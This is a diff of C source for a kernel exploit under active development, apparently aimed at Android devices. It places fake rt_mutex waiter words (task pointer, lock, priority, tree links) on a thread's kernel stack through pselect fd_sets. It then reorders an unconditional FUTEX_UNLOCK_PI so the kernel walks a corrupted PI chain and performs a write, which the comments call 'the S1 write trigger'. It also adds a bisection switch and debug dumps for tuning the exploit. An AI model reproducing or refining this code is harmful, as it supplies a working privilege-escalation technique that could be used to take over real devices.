@@ -9,7 +9,7 @@
 #define SLIDE_PSELECT_NFDS PSELECT_ROUTE_NFDS
 #define SLIDE_PSELECT_PAD_BYTES 0
 #ifndef SLIDE_PSELECT_WORD_SHIFT
-#define SLIDE_PSELECT_WORD_SHIFT 15
+#define SLIDE_PSELECT_WORD_SHIFT 0
 #endif
 #define SLIDE_WAIT_SECONDS 1
 #define SLIDE_WAIT_NSEC 20000000
@@ -241,28 +241,52 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
    * match an unknown stack address). The original LOGGERS parent's +8
    * collateral crashed munch on the first fired write — that offset was
    * analogy-derived, never live-verified. */
-  uint64_t k40_parent = fake_lock ? (uint64_t)((uintptr_t)fake_lock + 0x200) : 1;
+  uint64_t k40_parent =
+      fake_lock ? (uint64_t)(((uintptr_t)fake_lock + 0x200) | 1) : 1;
   struct slide_waiter_word {
     int word;
     uint64_t value;
     const char *name;
   } words[] = {
-    {0, k40_shape ? k40_parent : 1, "tree_parent_color"},
+    {0, k40_shape ? k40_parent : 1, "tree_pc"},
     {1, 0, "tree_right"},
     {2, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "tree_left"},
-    {3, k40_shape ? 0 : SLIDE_LOGGERS_0_1, "pi_parent_color"},
-    {4, 0, "pi_right"},
-    {5, k40_shape ? 0 : SLIDE_RANDOM_BOOT_ID_DATA, "pi_left"},
-    {6, SLIDE_INIT_TASK, "task"},
-    {7, fake_lock, "lock"},
-    {8, FAKE_WAITER_PRIO, "prio"},
-    {9, 0, "deadline"},
+    {3, FAKE_WAITER_PRIO, "tree_prio"},
+    {4, 0, "tree_deadline"},
+    {5, k40_shape ? k40_parent : SLIDE_LOGGERS_0_1, "pi_pc"},
+    {6, 0, "pi_right"},
+    {7, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "pi_left"},
+    {8, FAKE_WAITER_PRIO, "pi_prio"},
+    {9, 0, "pi_deadline"},
+    {10, SLIDE_INIT_TASK, "task"},
+    {11, (uint64_t)(uintptr_t)fake_lock, "lock"},
+    {12, 3, "wake_state"},
+    {13, 0, "ww_ctx"},
   };
   pr_info("slide fdsets paint_links=%d k40=%d words=%zu\n",
           paint_links, k40_shape, sizeof(words) / sizeof(words[0]));
+  /* SLIDE_PAINT_ONLY=csv — paint only the listed waiter words (word-set
+   * bisection against the walk crash); unset = paint all */
+  int only_mask = 0;
+  {
+    const char *o = getenv("SLIDE_PAINT_ONLY");
+    if (o && *o) {
+      char buf[64];
+      snprintf(buf, sizeof(buf), "%s", o);
+      char *tok = strtok(buf, ",");
+      while (tok) {
+        int wi = atoi(tok);
+        if (wi >= 0 && wi < 32) only_mask |= (1 << wi);
+        tok = strtok(NULL, ",");
+      }
+    }
+  }
   for (size_t i = 0; i < sizeof(words) / sizeof(words[0]); i++) {
     struct slide_waiter_word *w = &words[i];
     if (!paint_links && w->word <= 5) {
+      continue;
+    }
+    if (only_mask && !(only_mask & (1 << w->word))) {
       continue;
     }
     slide_pselect_put_waiter_word(
@@ -505,7 +529,7 @@ static void *slide_bootid_watchdog(void *arg __attribute__((unused))) {
         }
       }
     }
-    usleep(500);
+    usleep(100);
   }
   return NULL;
 }
@@ -526,12 +550,10 @@ void slide_pselect_stack_copy(void) {
    * lost race the walk's fake_lock lands in live F2FS/radix structures.
    * Stall on tmpfs (memfd) instead: same DONTNEED-eviction faults for
    * the overlay window, zero F2FS competition. */
-  int stall_fd = (int)syscall(__NR_memfd_create, "ionstack_out", 0);
-  const char *stall_path = "memfd:ionstack_out";
-  if (stall_fd < 0) {
-    stall_path = "/data/local/tmp/ionstack_out.page";
-    stall_fd = open(stall_path, O_RDWR | O_CREAT | O_CLOEXEC, 0600);
-  }
+  int stall_fd = -1; /* k40-faithful: stack fdsets only */
+  const char *stall_path = "stack (k40-faithful)";
+  if (0) { /* stall page path disabled: out must be a STACK fd_set so the
+            * kernel-side copy parks on the waiter thread kernel stack */ }
   void *out_page = MAP_FAILED;
   if (stall_fd >= 0) {
     if (ftruncate(stall_fd, (off_t)page_size) == 0) {
@@ -546,8 +568,14 @@ void slide_pselect_stack_copy(void) {
 
   int pipefd[2] = {-1, -1};
   SYSCHK(pipe(pipefd));
-  /* Always-ready source: /dev/null O_RDWR polls readable AND writable. */
-  int block_fd = open("/dev/null", O_RDWR | O_CLOEXEC);
+  /* k40-faithful: pass the PIPE WRITE END as the fd every painted fd
+   * dup2s - never readable, so pselect parks its fdsets on the kernel
+   * stack for the whole window (the freed waiter lives there). */
+  int block_fd = (int)syscall(SYS_timerfd_create, CLOCK_MONOTONIC, 0);
+  if (block_fd < 0) {
+    pr_warning("slide timerfd_create errno=%d; pipe read fallback", errno);
+    block_fd = pipefd[0];
+  }
   if (block_fd < 0) {
     pr_warning("slide /dev/null open failed errno=%d; using pipe write end\n",
                errno);
@@ -619,6 +647,24 @@ void slide_pselect_stack_copy(void) {
 
   int ret = pselect(SLIDE_PSELECT_NFDS, &in, out, &ex, timeoutp, NULL);
   int saved_errno = errno;
+  /* paint plumbing oracle: request words + post-copy-back state */
+  {
+    uint64_t *i64 = (uint64_t *)&in;
+    uint64_t *o64 = (uint64_t *)&stack_out;
+    uint64_t *e64 = (uint64_t *)&ex;
+    pr_info("slide paint-check in/out/ex w0..4:");
+    for (int wi = 0; wi <= 4; wi++) {
+      fprintf(stderr, " i%d=%016llx", wi, (unsigned long long)i64[wi]);
+    }
+    for (int wi = 0; wi <= 4; wi++) {
+      fprintf(stderr, " o%d=%016llx", wi, (unsigned long long)o64[wi]);
+    }
+    for (int wi = 0; wi <= 4; wi++) {
+      fprintf(stderr, " e%d=%016llx", wi, (unsigned long long)e64[wi]);
+    }
+    fprintf(stderr, "\n");
+    fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+  }
   struct timespec tj0, tj1;
   clock_gettime(CLOCK_MONOTONIC, &tj0);
   if (thr_ok) {
@@ -839,18 +885,21 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
            &slide_f_pi_target, 0);
   pr_info("slide waiter tid=%d wait_requeue ret=%ld errno=%d\n",
           tid, wait_ret, errno);
-  if (wait_ret == 0) {
-    errno = 0;
+  /* k40-faithful order: PAINT WINDOW FIRST (pselect parks the waiter
+   * words on this thread's kernel stack), then the UNCONDITIONAL chain
+   * unlock — FUTEX_UNLOCK_PI walks the corrupted chain lock's waiters
+   * tree (still holding the stale waiter) and runs remove_waiter on the
+   * PAINTED words = the S1 write trigger. The port had this skipped on
+   * wait-error AND ordered before the paint (both wrong). */
+  slide_pselect_stack_copy();
+
+  errno = 0;
+  {
     long unlock_ret = futex_op(&slide_f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
     pr_info("slide waiter tid=%d unlock chain ret=%ld errno=%d\n",
             tid, unlock_ret, errno);
-  } else {
-    /* EDEADLK/ETIMEDOUT: chain state corrupted by the rollback; unlocking
-     * walks it and hangs. Skip - child exit cleans up futex state. */
-    pr_info("slide waiter tid=%d skipping chain unlock (wait err)\n", tid);
   }
 
-  slide_pselect_stack_copy();
   atomic_store(&slide_route_done, 1);
 
   for (;;) {
